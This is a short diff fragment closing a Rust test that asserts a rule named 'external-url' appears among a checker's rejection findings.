+        assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    }
+}
